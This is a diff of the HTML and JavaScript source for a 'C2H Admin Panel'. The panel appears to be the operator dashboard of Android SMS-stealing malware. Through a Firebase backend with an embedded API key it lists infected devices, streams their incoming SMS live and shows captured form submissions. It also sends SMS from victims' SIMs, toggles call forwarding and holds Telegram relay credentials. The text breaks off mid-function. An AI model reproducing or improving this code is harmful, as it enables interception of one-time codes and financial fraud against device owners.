@@ -4,31 +4,186 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <title>C2H Admin Panel</title>
-    <!-- Firebase SDK for Realtime Database -->
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
     
     <style>
-        /* --- GLOBAL THEME & VARIABLES --- */
-        :root {
-            --bg-dark: #1E1E1E;
-            --primary-dark: #121212;
-            --text-primary: #FFFFFF;
-            --text-secondary: #B0B0B0;
-            --card-dark: #2C2C2C;
-            --accent-blue: #3498DB;
-            --online-status: #2ECC71;
-            --offline-status: #E74C3C;
-            --button-gradient: linear-gradient(135deg, #4A00E0, #8E2DE2);
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
         }
 
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
-        body { background-color: var(--bg-dark); color: var(--text-primary); display: flex; flex-direction: column; height: 100vh; overflow: hidden; }
+        body {
+            background-color: #1E1E1E;
+            color: #FFFFFF;
+            min-height: 100vh;
+        }
 
-        /* --- LOGIN PAGE STYLES --- */
+        /* Header */
+        .header {
+            background-color: #121212;
+            padding: 15px 20px;
+            text-align: center;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.5);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .header h1 { font-size: 20px; font-weight: bold; }
+        .back-btn {
+            position: absolute;
+            left: 15px;
+            background: none;
+            border: none;
+            color: #3498DB;
+            font-size: 24px;
+            cursor: pointer;
+        }
+
+        /* Pages */
+        .page {
+            display: none;
+            flex-direction: column;
+            height: 100vh;
+            overflow: hidden;
+        }
+        .page.active { display: flex; }
+
+        /* Scrollable Content */
+        .content-scroll {
+            flex: 1;
+            overflow-y: auto;
+            padding: 15px;
+        }
+
+        /* Buttons */
+        .btn {
+            background: linear-gradient(135deg, #4A00E0, #8E2DE2);
+            color: white;
+            border: none;
+            padding: 12px 15px;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            text-align: center;
+        }
+        .btn-danger { background: #E74C3C; }
+        .btn-outline {
+            background: transparent;
+            border: 1px solid #B0B0B0;
+            color: white;
+        }
+        .main-buttons {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        .grid-2x2 {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+        .full-width { grid-column: span 2; }
+
+        /* Cards */
+        .card {
+            background-color: #2C2C2C;
+            border: 1px solid #3498DB;
+            border-radius: 10px;
+            padding: 15px;
+            margin-bottom: 12px;
+            position: relative;
+            cursor: pointer;
+        }
+        .card-title { font-size: 16px; font-weight: bold; margin-bottom: 5px; }
+        .card-text { font-size: 13px; color: #B0B0B0; margin-bottom: 3px; }
+        .delete-icon {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #E74C3C;
+            font-size: 20px;
+            cursor: pointer;
+        }
+        .delete-icon-top {
+            top: 15px;
+            transform: none;
+        }
+
+        /* Status */
+        .status-dot {
+            display: inline-block;
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            margin-right: 5px;
+        }
+        .online { background-color: #2ECC71; box-shadow: 0 0 8px #2ECC71; }
+        .offline { background-color: #E74C3C; }
+        .text-online { color: #2ECC71; }
+        .text-offline { color: #E74C3C; }
+
+        /* Inputs */
+        .input-field {
+            width: 100%;
+            background: #121212;
+            border: 1px solid #B0B0B0;
+            color: white;
+            padding: 12px;
+            border-radius: 6px;
+            margin-bottom: 15px;
+            font-size: 14px;
+        }
+        .input-field:focus { outline: none; border-color: #3498DB; }
+        textarea.input-field { height: 100px; resize: none; }
+
+        /* Modal Overlay */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .modal-overlay.active { display: flex; }
+        .modal-content {
+            background: #2C2C2C;
+            border: 1px solid #3498DB;
+            border-radius: 12px;
+            padding: 20px;
+            width: 100%;
+            max-width: 350px;
+        }
+        .modal-title {
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        .modal-actions {
+            display: flex;
+            gap: 10px;
+            margin-top: 10px;
+        }
+
+        /* Login Page */
         .login-container {
             display: flex;
-            flex-direction: column;
             justify-content: center;
             align-items: center;
             height: 100vh;
@@ -36,14 +191,13 @@
             padding: 20px;
         }
         .login-card {
-            background: var(--card-dark);
+            background: #2C2C2C;
             border-radius: 20px;
             padding: 40px 30px;
             width: 100%;
             max-width: 350px;
             text-align: center;
-            box-shadow: 0 15px 35px rgba(0,0,0,0.5);
-            border: 1px solid rgba(52, 152, 219, 0.3);
+            border: 1px solid #3498DB;
         }
         .channel-logo {
             width: 100px;
@@ -51,36 +205,30 @@
             border-radius: 50%;
             object-fit: cover;
             margin-bottom: 20px;
-            border: 3px solid var(--accent-blue);
-            box-shadow: 0 0 20px rgba(52,152,219,0.5);
+            border: 3px solid #3498DB;
         }
         .login-title {
             font-size: 24px;
             font-weight: bold;
             margin-bottom: 25px;
-            background: var(--button-gradient);
+            background: linear-gradient(135deg, #4A00E0, #8E2DE2);
             -webkit-background-clip: text;
             background-clip: text;
             color: transparent;
         }
         .login-input {
             width: 100%;
-            background: var(--primary-dark);
-            border: 1px solid var(--text-secondary);
-            color: var(--text-primary);
-            padding: 14px 18px;
+            background: #121212;
+            border: 1px solid #B0B0B0;
+            color: white;
+            padding: 14px;
             border-radius: 10px;
             font-size: 16px;
             margin-bottom: 20px;
             text-align: center;
-            letter-spacing: 2px;
-        }
-        .login-input:focus {
-            outline: none;
-            border-color: var(--accent-blue);
         }
         .login-btn {
-            background: var(--button-gradient);
+            background: linear-gradient(135deg, #4A00E0, #8E2DE2);
             color: white;
             border: none;
             padding: 14px;
@@ -89,524 +237,464 @@
             font-weight: bold;
             cursor: pointer;
             width: 100%;
-            transition: transform 0.2s;
         }
-        .login-btn:active { transform: scale(0.98); }
         .forgot-password {
             display: block;
             margin-top: 20px;
-            color: var(--text-secondary);
-            text-decoration: none;
+            color: #B0B0B0;
             font-size: 14px;
             cursor: pointer;
-            transition: color 0.2s;
+            text-align: center;
         }
-        .forgot-password:hover { color: var(--accent-blue); }
         .error-msg {
-            color: var(--offline-status);
+            color: #E74C3C;
             font-size: 13px;
             margin-top: 10px;
             display: none;
         }
 
-        /* --- HEADERS --- */
-        .header { background-color: var(--primary-dark); padding: 15px 20px; text-align: center; box-shadow: 0 2px 10px rgba(0,0,0,0.5); position: relative; z-index: 10; display: flex; justify-content: center; align-items: center; }
-        .header h1 { font-size: 20px; font-weight: bold; margin: 0; }
-        .back-btn { position: absolute; left: 15px; background: none; border: none; color: var(--accent-blue); font-size: 24px; cursor: pointer; padding: 0 10px; }
-
-        /* --- VIEWS (PAGES) --- */
-        .view { display: none; flex-direction: column; flex: 1; height: 100%; overflow: hidden; }
-        .view.active { display: flex; }
-        .content-area { padding: 15px; flex: 1; overflow-y: auto; }
-
-        /* --- BUTTONS --- */
-        .btn { background: var(--button-gradient); color: var(--text-primary); border: none; padding: 12px 15px; border-radius: 8px; font-size: 14px; font-weight: bold; cursor: pointer; text-align: center; transition: opacity 0.2s; width: 100%; }
-        .btn:active { opacity: 0.8; }
-        .btn-danger { background: var(--offline-status); }
-        .btn-outline { background: transparent; border: 1px solid var(--text-secondary); color: var(--text-primary); }
-        .main-buttons { display: flex; gap: 10px; margin-bottom: 20px; }
-        .grid-2x2 { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 15px; }
-        .full-width { grid-column: span 2; }
-
-        /* --- CARDS --- */
-        .card { background-color: var(--card-dark); border: 1px solid var(--accent-blue); border-radius: 10px; padding: 15px; margin-bottom: 12px; position: relative; cursor: pointer; transition: all 0.3s ease; }
-        .card-title { font-size: 16px; font-weight: bold; margin-bottom: 5px; color: var(--text-primary); }
-        .card-text { font-size: 13px; color: var(--text-secondary); margin-bottom: 3px; }
-        
-        @keyframes highlightNew {
-            0% { background-color: rgba(46, 204, 113, 0.4); border-color: var(--online-status); transform: scale(0.98); }
-            100% { background-color: var(--card-dark); border-color: var(--accent-blue); transform: scale(1); }
+        /* SMS List Container - Takes remaining space */
+        .sms-container {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            min-height: 0;
         }
-        .new-item { animation: highlightNew 1.5s ease-out; }
-
-        /* --- STATUS & ICONS --- */
-        .status-dot { height: 10px; width: 10px; border-radius: 50%; display: inline-block; margin-right: 5px; }
-        .online { background-color: var(--online-status); box-shadow: 0 0 8px var(--online-status); }
-        .offline { background-color: var(--offline-status); }
-        .status-text { font-size: 12px; font-weight: bold; }
-        .text-online { color: var(--online-status); }
-        .text-offline { color: var(--offline-status); }
-        .delete-icon { position: absolute; right: 15px; top: 50%; transform: translateY(-50%); color: var(--offline-status); font-size: 20px; cursor: pointer; padding: 10px; }
-        .delete-icon-top { top: 15px; transform: none; }
-
-        /* --- INPUTS --- */
-        .input-field { width: 100%; background: var(--primary-dark); border: 1px solid var(--text-secondary); color: var(--text-primary); padding: 12px; border-radius: 6px; margin-bottom: 15px; font-size: 14px; }
-        .input-field:focus { outline: none; border-color: var(--accent-blue); }
-        textarea.input-field { height: 100px; resize: none; }
-
-        /* --- CUSTOM MODALS --- */
-        .modal-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); z-index: 100; justify-content: center; align-items: center; padding: 20px; }
-        .modal-overlay.active { display: flex; }
-        .modal-content { background: var(--card-dark); border: 1px solid var(--accent-blue); border-radius: 12px; padding: 20px; width: 100%; max-width: 400px; box-shadow: 0 5px 15px rgba(0,0,0,0.5); }
-        .modal-title { font-size: 18px; font-weight: bold; margin-bottom: 15px; text-align: center; }
-        .modal-actions { display: flex; gap: 10px; margin-top: 10px; }
-
-        /* --- FORGET PASSWORD CUSTOM MODAL --- */
-        .forgot-modal-content {
-            background: linear-gradient(135deg, var(--card-dark), #1a1a2e);
-            border: 2px solid var(--accent-blue);
-            text-align: center;
+        .sms-list {
+            flex: 1;
+            overflow-y: auto;
         }
-        .forgot-modal-icon {
-            font-size: 50px;
-            margin-bottom: 15px;
-        }
-        .forgot-modal-text {
-            font-size: 18px;
-            font-weight: bold;
-            color: var(--online-status);
-            margin-bottom: 20px;
-            line-height: 1.5;
-        }
-        .forgot-modal-subtext {
-            font-size: 14px;
-            color: var(--text-secondary);
-            margin-bottom: 20px;
-        }
-
-        ::-webkit-scrollbar { width: 5px; }
-        ::-webkit-scrollbar-track { background: var(--bg-dark); }
-        ::-webkit-scrollbar-thumb { background: var(--text-secondary); border-radius: 5px; }
     </style>
 </head>
 <body>
 
-    <!-- ========== LOGIN PAGE ========== -->
-    <div id="login-page" class="login-container">
-        <div class="login-card">
-            <img src="https://i.ibb.co/1tjQn5cf/38b284797bc8.jpg" alt="Channel Logo" class="channel-logo">
-            <div class="login-title">C2H ADMIN</div>
-            <input type="password" id="login-password" class="login-input" placeholder="Enter Password" autocomplete="off">
-            <button class="login-btn" onclick="checkLogin()">LOGIN</button>
-            <a class="forgot-password" onclick="showForgotModal()">Forget Password?</a>
-            <div id="login-error" class="error-msg">Invalid Password! Try Again.</div>
-        </div>
+<!-- LOGIN PAGE -->
+<div id="login-page" class="login-container">
+    <div class="login-card">
+        <img src="https://i.ibb.co/1tjQn5cf/38b284797bc8.jpg" alt="Logo" class="channel-logo">
+        <div class="login-title">C2H ADMIN</div>
+        <input type="password" id="login-password" class="login-input" placeholder="Enter Password">
+        <button class="login-btn" onclick="checkLogin()">LOGIN</button>
+        <div class="forgot-password" onclick="showForgotModal()">Forget Password?</div>
+        <div id="login-error" class="error-msg">Invalid Password!</div>
     </div>
+</div>
 
-    <!-- ========== FORGET PASSWORD CUSTOM MODAL (NO LINK) ========== -->
-    <div id="modal-forgot" class="modal-overlay">
-        <div class="modal-content forgot-modal-content">
-            <div class="forgot-modal-icon">🔐</div>
-            <div class="forgot-modal-text">Beta Tere Bass Ki Baat Nahi<br>Baap Se Password Puch</div>
-            <div class="forgot-modal-subtext">⚠️ Unauthorized access is prohibited</div>
-            <button class="btn" onclick="closeModal('modal-forgot')">OK</button>
-        </div>
-    </div>
+<!-- MAIN PANEL CONTAINER -->
+<div id="panel-container" style="display: none; height: 100vh; flex-direction: column;">
 
-    <!-- ========== MAIN PANEL (HIDDEN BY DEFAULT) ========== -->
-    <div id="panel-container" style="display: none; flex-direction: column; height: 100vh;">
-
-        <!-- VIEW 1: MAIN DASHBOARD -->
-        <div id="view-dashboard" class="view active">
-            <div class="header"><h1>C2H Admin Panel</h1></div>
-            <div class="content-area">
-                <div class="main-buttons">
-                    <button class="btn" onclick="openModal('modal-forwarding')">UPDATE FORWARDING</button>
-                    <button class="btn" onclick="openModal('modal-telegram')">UPDATE TELEGRAM</button>
-                </div>
-                <h3 style="margin-bottom: 10px; font-size: 16px;">Registered Devices</h3>
-                <div id="device-list"></div>
+    <!-- PAGE 1: MAIN DASHBOARD -->
+    <div id="page-dashboard" class="page active">
+        <div class="header"><h1>C2H Admin Panel</h1></div>
+        <div class="content-scroll">
+            <div class="main-buttons">
+                <button class="btn" onclick="openModal('modal-forwarding')">UPDATE FORWARDING</button>
+                <button class="btn" onclick="openModal('modal-telegram')">UPDATE TELEGRAM</button>
             </div>
+            <h3 style="margin-bottom: 10px;">Registered Devices</h3>
+            <div id="device-list"></div>
         </div>
+    </div>
 
-        <!-- VIEW 2: DEVICE CONTROL -->
-        <div id="view-device-control" class="view">
-            <div class="header">
-                <button class="back-btn" onclick="switchView('view-dashboard')">❮</button>
-                <div>
-                    <h1>Device Control</h1>
-                    <div style="font-size: 12px; color: var(--text-secondary); margin-top: 3px;">
-                        <span id="control-status-dot" class="status-dot offline"></span>
-                        Controlling: <span id="control-device-name">Loading...</span>
-                    </div>
+    <!-- PAGE 2: DEVICE CONTROL -->
+    <div id="page-device-control" class="page">
+        <div class="header">
+            <button class="back-btn" onclick="showPage('dashboard')">❮</button>
+            <div>
+                <h1>Device Control</h1>
+                <div style="font-size: 12px; color: #B0B0B0;">
+                    <span id="control-status-dot" class="status-dot offline"></span>
+                    Controlling: <span id="control-device-name">-</span>
                 </div>
             </div>
-            <div class="content-area" style="display: flex; flex-direction: column;">
-                <div class="grid-2x2">
-                    <button class="btn" onclick="switchView('view-forms')">GET FORMS</button>
-                    <button class="btn" onclick="openModal('modal-send-sms')">SEND SMS</button>
-                    <button class="btn full-width" onclick="openModal('modal-call-forward')">CALL FORWARDING</button>
-                </div>
-                <h3 style="margin: 15px 0 10px 0; font-size: 16px;">Received SMS <span style="font-size:10px; color:var(--online-status);">(Live 🟢)</span></h3>
-                <div id="sms-list" style="flex: 1; overflow-y: auto; padding-bottom: 20px;"></div>
+        </div>
+        <div class="content-scroll" style="display: flex; flex-direction: column;">
+            <div class="grid-2x2">
+                <button class="btn" onclick="showPage('forms')">GET FORMS</button>
+                <button class="btn" onclick="openModal('modal-send-sms')">SEND SMS</button>
+                <button class="btn full-width" onclick="openModal('modal-call-forward')">CALL FORWARDING</button>
             </div>
-        </div>
-
-        <!-- VIEW 3: FORM SUBMISSIONS -->
-        <div id="view-forms" class="view">
-            <div class="header">
-                <button class="back-btn" onclick="switchView('view-device-control')">❮</button>
-                <h1>Form Data List <span style="font-size:12px; color:var(--online-status);">(Live 🟢)</span></h1>
-            </div>
-            <div class="content-area" id="form-list"></div>
-        </div>
-
-    </div>
-
-    <!-- OTHER MODALS -->
-    <div id="modal-forwarding" class="modal-overlay">
-        <div class="modal-content">
-            <div class="modal-title">Update Forwarding Number</div>
-            <input type="text" id="inp-fwd-num" class="input-field" placeholder="e.g. +919876543210">
-            <div class="modal-actions">
-                <button class="btn btn-outline" onclick="closeModal('modal-forwarding')">Cancel</button>
-                <button class="btn" onclick="saveConfig('forwarding')">Update</button>
-            </div>
-        </div>
-    </div>
-
-    <div id="modal-telegram" class="modal-overlay">
-        <div class="modal-content">
-            <div class="modal-title">Update Telegram Details</div>
-            <input type="text" id="inp-bot-token" class="input-field" placeholder="Bot Token">
-            <input type="text" id="inp-chat-id" class="input-field" placeholder="Chat ID">
-            <div class="modal-actions">
-                <button class="btn btn-outline" onclick="closeModal('modal-telegram')">Cancel</button>
-                <button class="btn" onclick="saveConfig('telegram')">Update</button>
-            </div>
-        </div>
-    </div>
-
-    <div id="modal-send-sms" class="modal-overlay">
-        <div class="modal-content">
-            <div class="modal-title">Send SMS</div>
-            <input type="text" id="inp-sms-num" class="input-field" placeholder="Target Phone Number">
-            <textarea id="inp-sms-msg" class="input-field" placeholder="Type message here..."></textarea>
-            <select id="inp-sms-sim" class="input-field">
-                <option value="0">SIM 1</option>
-                <option value="1">SIM 2</option>
-            </select>
-            <div class="modal-actions">
-                <button class="btn btn-outline" onclick="closeModal('modal-send-sms')">Cancel</button>
-                <button class="btn" onclick="sendCommand('send_sms')">Send SMS</button>
-            </div>
-        </div>
-    </div>
-
-    <div id="modal-call-forward" class="modal-overlay">
-        <div class="modal-content">
-            <div class="modal-title">Call Forwarding</div>
-            <input type="text" id="inp-call-num" class="input-field" placeholder="Forward To Number">
-            <select id="inp-call-sim" class="input-field">
-                <option value="0">SIM 1</option>
-                <option value="1">SIM 2</option>
-            </select>
-            <div class="modal-actions">
-                <button class="btn btn-danger" onclick="sendCommand('call_forward', 'disable')">Deactivate</button>
-                <button class="btn" onclick="sendCommand('call_forward', 'enable')">Activate</button>
-            </div>
-            <button class="btn btn-outline" style="margin-top: 10px;" onclick="closeModal('modal-call-forward')">Cancel</button>
-        </div>
-    </div>
-
-    <div id="modal-confirm" class="modal-overlay">
-        <div class="modal-content">
-            <div class="modal-title">Delete this item?</div>
-            <div class="modal-actions">
-                <button class="btn btn-outline" onclick="closeModal('modal-confirm')">NO</button>
-                <button class="btn btn-danger" id="btn-confirm-yes">YES</button>
-            </div>
-        </div>
-    </div>
-
-    <div id="modal-success" class="modal-overlay">
-        <div class="modal-content">
-            <div class="modal-title" id="success-msg-text" style="color: var(--online-status);">Command sent successfully!</div>
-            <button class="btn" onclick="closeModal('modal-success')">OK</button>
-        </div>
-    </div>
-
-    <!-- JAVASCRIPT LOGIC -->
-    <script>
-        // 🔥 FIREBASE INIT (Realtime Database)
-        const firebaseConfig = {
-            apiKey: "AIzaSyA41nx2wZhT3ktQhL9EfPJypAjpfQ4DPkY",
-            databaseURL: "https://c2htest3-default-rtdb.firebaseio.com",
-            projectId: "c2hpanel",
-            appId: "1:595206586604:android:2590194164b54e8e62a5c9"
-        };
-        
-        // Initialize only if not already initialized
-        if (!firebase.apps.length) {
-            firebase.initializeApp(firebaseConfig);
-        }
-        const db = firebase.database();
-
-        let currentDeviceId = null;
-        let devicesData = {};
-        let deleteAction = null;
-
-        // ========== LOGIN FUNCTIONS ==========
-        function checkLogin() {
-            const password = document.getElementById('login-password').value;
-            const errorDiv = document.getElementById('login-error');
             
-            if (password === "12345") {
-                // Successful login - hide login page and show panel
-                document.getElementById('login-page').style.display = 'none';
-                document.getElementById('panel-container').style.display = 'flex';
-                errorDiv.style.display = 'none';
-                // Initialize panel data after login
-                initializePanel();
-            } else {
-                errorDiv.style.display = 'block';
-                document.getElementById('login-password').value = '';
-                document.getElementById('login-password').focus();
-            }
-        }
+            <div class="sms-container">
+                <h3 style="margin-bottom: 10px;">Received SMS <span style="font-size:10px; color:#2ECC71;">(Live 🟢)</span></h3>
+                <div id="sms-list" class="sms-list"></div>
+            </div>
+        </div>
+    </div>
 
-        function showForgotModal() {
-            openModal('modal-forgot');
-        }
+    <!-- PAGE 3: FORM SUBMISSIONS -->
+    <div id="page-forms" class="page">
+        <div class="header">
+            <button class="back-btn" onclick="showPage('device-control')">❮</button>
+            <h1>Form Data List <span style="font-size:12px; color:#2ECC71;">(Live 🟢)</span></h1>
+        </div>
+        <div class="content-scroll" id="form-list"></div>
+    </div>
 
-        // Enter key se bhi login ho
-        document.getElementById('login-password').addEventListener('keypress', function(e) {
-            if (e.key === 'Enter') {
-                checkLogin();
-            }
-        });
+</div>
 
-        // ========== PANEL FUNCTIONS ==========
-        function initializePanel() {
-            loadConfig();
-            loadDevices();
-        }
+<!-- MODALS -->
+<div id="modal-forwarding" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-title">Update Forwarding Number</div>
+        <input type="text" id="inp-fwd-num" class="input-field" placeholder="e.g. +919876543210">
+        <div class="modal-actions">
+            <button class="btn btn-outline" onclick="closeModal('modal-forwarding')">Cancel</button>
+            <button class="btn" onclick="saveForwarding()">Update</button>
+        </div>
+    </div>
+</div>
 
-        function loadConfig() {
-            db.ref('config').on('value', snapshot => {
-                const data = snapshot.val();
-                if(data) {
-                    if(data.sms_forward) document.getElementById('inp-fwd-num').value = data.sms_forward.forward_number || '';
-                    if(data.telegram) {
-                        document.getElementById('inp-bot-token').value = data.telegram.telegram_bot_token || '';
-                        document.getElementById('inp-chat-id').value = data.telegram.telegram_chat_id || '';
-                    }
-                }
-            });
-        }
+<div id="modal-telegram" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-title">Update Telegram Details</div>
+        <input type="text" id="inp-bot-token" class="input-field" placeholder="Bot Token">
+        <input type="text" id="inp-chat-id" class="input-field" placeholder="Chat ID">
+        <div class="modal-actions">
+            <button class="btn btn-outline" onclick="closeModal('modal-telegram')">Cancel</button>
+            <button class="btn" onclick="saveTelegram()">Update</button>
+        </div>
+    </div>
+</div>
 
-        function loadDevices() {
-            db.ref('devices').on('value', snapshot => {
-                devicesData = snapshot.val() || {};
-                renderDevices();
-            });
-        }
+<div id="modal-send-sms" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-title">Send SMS</div>
+        <input type="text" id="inp-sms-num" class="input-field" placeholder="Target Phone Number">
+        <textarea id="inp-sms-msg" class="input-field" placeholder="Type message here..."></textarea>
+        <select id="inp-sms-sim" class="input-field">
+            <option value="0">SIM 1</option>
+            <option value="1">SIM 2</option>
+        </select>
+        <button class="btn" onclick="sendSmsCommand()">Send SMS</button>
+        <button class="btn btn-outline" style="margin-top:10px;" onclick="closeModal('modal-send-sms')">Cancel</button>
+    </div>
+</div>
 
-        function switchView(viewId) {
-            document.querySelectorAll('#panel-container .view').forEach(v => v.classList.remove('active'));
-            document.getElementById(viewId).classList.add('active');
-        }
+<div id="modal-call-forward" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-title">Call Forwarding</div>
+        <input type="text" id="inp-call-num" class="input-field" placeholder="Forward To Number">
+        <select id="inp-call-sim" class="input-field">
+            <option value="0">SIM 1</option>
+            <option value="1">SIM 2</option>
+        </select>
+        <div class="modal-actions">
+            <button class="btn btn-danger" onclick="sendCallCommand('disable')">Deactivate</button>
+            <button class="btn" onclick="sendCallCommand('enable')">Activate</button>
+        </div>
+        <button class="btn btn-outline" style="margin-top:10px;" onclick="closeModal('modal-call-forward')">Cancel</button>
+    </div>
+</div>
 
-        function openModal(modalId) { 
-            document.getElementById(modalId).classList.add('active'); 
+<div id="modal-confirm" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-title">Delete this item?</div>
+        <div class="modal-actions">
+            <button class="btn btn-outline" onclick="closeModal('modal-confirm')">NO</button>
+            <button class="btn btn-danger" id="confirm-yes-btn">YES</button>
+        </div>
+    </div>
+</div>
+
+<div id="modal-forgot" class="modal-overlay">
+    <div class="modal-content" style="text-align: center;">
+        <div style="font-size: 50px; margin-bottom: 15px;">🔐</div>
+        <div class="modal-title" style="color: #2ECC71;">Beta Tere Bass Ki Baat Nahi<br>Baap Se Password Puch</div>
+        <button class="btn" onclick="closeModal('modal-forgot')">OK</button>
+    </div>
+</div>
+
+<div id="modal-success" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-title" style="color: #2ECC71;" id="success-msg">Command sent successfully!</div>
+        <button class="btn" onclick="closeModal('modal-success')">OK</button>
+    </div>
+</div>
+
+<script>
+// Firebase Config
+const firebaseConfig = {
+    apiKey: "AIzaSyA41nx2wZhT3ktQhL9EfPJypAjpfQ4DPkY",
+    databaseURL: "https://c2htest3-default-rtdb.firebaseio.com",
+    projectId: "c2hpanel",
+    appId: "1:595206586604:android:2590194164b54e8e62a5c9"
+};
+
+if (!firebase.apps.length) firebase.initializeApp(firebaseConfig);
+const db = firebase.database();
+
+let currentDeviceId = null;
+let devicesData = {};
+let pendingDeleteAction = null;
+
+// ========== LOGIN ==========
+function checkLogin() {
+    const pwd = document.getElementById('login-password').value;
+    if (pwd === "12345") {
+        document.getElementById('login-page').style.display = 'none';
+        document.getElementById('panel-container').style.display = 'flex';
+        initPanel();
+    } else {
+        document.getElementById('login-error').style.display = 'block';
+        document.getElementById('login-password').value = '';
+    }
+}
+
+function showForgotModal() { openModal('modal-forgot'); }
+
+document.getElementById('login-password').addEventListener('keypress', function(e) {
+    if (e.key === 'Enter') checkLogin();
+});
+
+// ========== PANEL INIT ==========
+function initPanel() {
+    loadConfig();
+    loadDevices();
+}
+
+function loadConfig() {
+    db.ref('config/sms_forward').on('value', snap => {
+        if (snap.val()) document.getElementById('inp-fwd-num').value = snap.val().forward_number || '';
+    });
+    db.ref('config/telegram').on('value', snap => {
+        let data = snap.val();
+        if (data) {
+            document.getElementById('inp-bot-token').value = data.telegram_bot_token || '';
+            document.getElementById('inp-chat-id').value = data.telegram_chat_id || '';
         }
+    });
+}
+
+function loadDevices() {
+    db.ref('devices').on('value', snapshot => {
+        devicesData = snapshot.val() || {};
+        renderDevices();
+    });
+}
+
+function renderDevices() {
+    const container = document.getElementById('device-list');
+    if (!container) return;
+    container.innerHTML = '';
+    
+    for (let id in devicesData) {
+        let dev = devicesData[id];
+        let isOnline = checkOnline(dev.last_seen);
+        let statusClass = isOnline ? 'online' : 'offline';
+        let statusText = isOnline ? 'ONLINE' : 'OFFLINE';
         
-        function closeModal(modalId) { 
-            document.getElementById(modalId).classList.remove('active'); 
+        let card = document.createElement('div');
+        card.className = 'card';
+        card.onclick = () => selectDevice(id, dev);
+        card.innerHTML = `
+            <div class="card-title">${dev.brand || ''} ${dev.model || ''}</div>
+            <div class="card-text">📱 ${dev.phone_number || 'Unknown'}</div>
+            <div class="card-text">⚙️ ${dev.os_version || 'Unknown'} | 🔋 ${dev.battery_level || 0}%</div>
+            <div class="card-text">
+                <span class="status-dot ${statusClass}"></span>
+                <span class="${isOnline ? 'text-online' : 'text-offline'}">${statusText}</span>
+                <span style="color:#B0B0B0; font-size:11px;"> (${dev.last_seen || 'Never'})</span>
+            </div>
+            <div class="delete-icon" onclick="event.stopPropagation(); confirmDelete(() => deleteDevice('${id}'))">🗑️</div>
+        `;
+        container.appendChild(card);
+    }
+}
+
+function checkOnline(lastSeen) {
+    if (!lastSeen) return false;
+    let parts = lastSeen.split(/[- :]/);
+    if (parts.length < 6) return false;
+    let lastDate = new Date(parts[0], parts[1]-1, parts[2], parts[3], parts[4], parts[5]);
+    return (new Date() - lastDate) < 180000; // 3 minutes
+}
+
+function deleteDevice(id) {
+    db.ref('devices/' + id).remove();
+    db.ref('commands/' + id).remove();
+    closeModal('modal-confirm');
+    showSuccess('Device deleted!');
+}
+
+// ========== SELECT DEVICE ==========
+function selectDevice(id, dev) {
+    currentDeviceId = id;
+    document.getElementById('control-device-name').innerText = `${dev.brand || ''} ${dev.model || ''}`;
+    updateOnlineStatus(id);
+    
+    // Clear and load SMS
+    const smsContainer = document.getElementById('sms-list');
+    smsContainer.innerHTML = '';
+    
+    db.ref(`devices/${id}/received_sms`).off();
+    db.ref(`devices/${id}/received_sms`).on('child_added', snap => {
+        let sms = snap.val();
+        let div = document.createElement('div');
+        div.className = 'card';
+        div.id = `sms-${snap.key}`;
+        div.style.paddingRight = '40px';
+        div.innerHTML = `
+            <div class="card-title">📨 ${sms.sender || 'Unknown'}</div>
+            <div class="card-text" style="color:white; margin:5px 0;">${sms.message_body || ''}</div>
+            <div class="card-text" style="font-size:11px;">🕒 ${sms.received_at || ''}</div>
+            <div class="delete-icon delete-icon-top" onclick="event.stopPropagation(); confirmDelete(() => deleteSms('${snap.key}'))">🗑️</div>
+        `;
+        smsContainer.insertBefore(div, smsContainer.firstChild);
+    });
+    
+    db.ref(`devices/${id}/received_sms`).on('child_removed', snap => {
+        let el = document.getElementById(`sms-${snap.key}`);
+        if (el) el.remove();
+    });
+    
+    showPage('device-control');
+}
+
+function deleteSms(key) {
+    if (currentDeviceId) {
+        db.ref(`devices/${currentDeviceId}/received_sms/${key}`).remove();
+        closeModal('modal-confirm');
+    }
+}
+
+function updateOnlineStatus(deviceId) {
+    let dev = devicesData[deviceId];
+    if (dev) {
+        let isOnline = checkOnline(dev.last_seen);
+        let dot = document.getElementById('control-status-dot');
+        if (dot) dot.className = `status-dot ${isOnline ? 'online' : 'offline'}`;
+    }
+}
+
+// ========== FORM SUBMISSIONS PAGE ==========
+function loadForms() {
+    const container = document.getElementById('form-list');
+    container.innerHTML = '';
+    
+    if (!currentDeviceId) return;
+    
+    db.ref(`devices/${currentDeviceId}/form_submissions`).off();
+    db.ref(`devices/${currentDeviceId}/form_submissions`).on('child_added', snap => {
+        let form = snap.val();
+        let div = document.createElement('div');
+        div.className = 'card';
+        div.id = `form-${snap.key}`;
+        div.style.paddingRight = '40px';
+        div.innerHTML = `
